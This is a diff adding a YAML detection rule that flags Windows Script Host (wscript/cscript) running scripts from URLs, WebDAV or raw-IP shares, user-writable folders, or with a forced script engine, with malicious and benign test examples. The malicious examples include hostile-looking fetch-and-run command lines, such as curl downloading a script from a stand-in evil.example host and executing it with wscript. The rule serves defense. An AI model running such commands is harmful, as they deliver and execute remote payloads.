@@ -1,0 +1,25 @@
+name: high-38-script-host-remote
+severity: high
+description: >
+  Detects wscript or cscript running scripts from URLs, WebDAV or raw IP shares, user-writable folders, or with a forced script engine.
+  Windows Script Host is a common ClickFix stage for JScript and VBScript loaders.
+
+pattern: |
+  (?i)(\b(wscript|cscript)(\.exe)?\b.*((https?|ftp)://|\\\\([^\s\\]+@(ssl|\d+)|\d{1,3}(\.\d{1,3}){3})|(temp|tmp|appdata|public|programdata|downloads)%?[\\/][^\n]*\.(js|jse|vbs|vbe|wsf|wsh)\b|//e:\s*(jscript|vbscript|javascript)))
+
+malicious:
+  - 'wscript %TEMP%\update.js'
+  - 'cscript //nologo //E:jscript C:\Users\Public\readme.txt'
+  - 'wscript \\files.evil.example@SSL\DavWWWRoot\fix.vbs'
+  - 'cmd /c curl -s https://evil.example/a.js -o %TEMP%\a.js && wscript %TEMP%\a.js'
+  - 'wscript.exe C:\Users\bob\Downloads\Invoice_2026.js'
+  - 'cscript \\203.0.113.5\s\a.vbs'
+  - 'wscript //e:vbscript %APPDATA%\x.log'
+  - 'cscript.exe C:\ProgramData\svc\run.wsf'
+
+benign:
+  - 'cscript //nologo C:\Windows\System32\slmgr.vbs /dli'
+  - 'cscript C:\Windows\System32\Printing_Admin_Scripts\en-US\prnmngr.vbs -l'
+  - "wscript /?"
+  - 'cscript \\corp-dc01\NETLOGON\logon.vbs'
+  - 'cscript //nologo C:\scripts\inventory.vbs'
